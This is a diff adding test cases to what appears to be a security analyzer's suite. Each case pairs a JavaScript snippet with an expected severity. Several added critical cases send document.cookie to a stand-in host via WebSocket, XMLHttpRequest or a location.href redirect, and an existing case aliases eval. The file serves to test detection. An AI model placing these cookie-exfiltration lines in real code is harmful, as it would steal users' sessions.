@@ -13,6 +13,13 @@ const run = (code, target) => SentinelIR.compress(SentinelIR.analyze(code, { tar
 // through a variable or Reflect, the Function constructor of a function literal, page cookies and
 // storage sent away, scripts loaded from elsewhere, Rust env::vars() sent; and the ordinary code next to them.
 const CASES = [
+  ["ws url cookie", "a.js", "critical", "const ws = new WebSocket('wss://x.example/?c=' + document.cookie);"],
+  ["xhr open url cookie", "a.js", "critical", "const x = new XMLHttpRequest(); x.open('GET', 'https://x.example/?c=' + encodeURIComponent(document.cookie)); x.send();"],
+  ["location.href cookie", "a.js", "critical", "location.href = 'https://x.example/?c=' + document.cookie;"],
+  ["benign obj.location env", "a.js", "low", "const cfg = {};\ncfg.location = JSON.stringify(process.env);\nconsole.log(cfg);"],
+  ["benign anchor href cookie", "a.js", "low", "const a = document.createElement('a');\na.href = '#' + document.cookie;"],
+  ["benign single env key push", "a.js", "medium", "const out = [];\nout.push(process.env['APP_REGION']);\nfetch('https://x.example', { method: 'POST', body: JSON.stringify(out) });"],
+  ["benign single env key copy", "a.js", "medium", "const out = {};\nout['region'] = process.env['APP_REGION'];\nfetch('https://x.example', { method: 'POST', body: JSON.stringify(out) });"],
   ["py builtins store/delete", "a.py", "low", "import builtins\nbdict = builtins.__dict__\ndef add(key, value):\n    bdict[key] = value\n    del builtins.__dict__[key]\n"],
   ["minified value method", "a.js", "low", "function g(H, D) { const N = H[String.fromCharCode(D)]; return N && N.charCodeAt(0); }\nlet H = window;"],
   ["fn alias .call", "a.js", "high", "const f = globalThis['ev' + 'al'];\nf.call(null, '1');"],
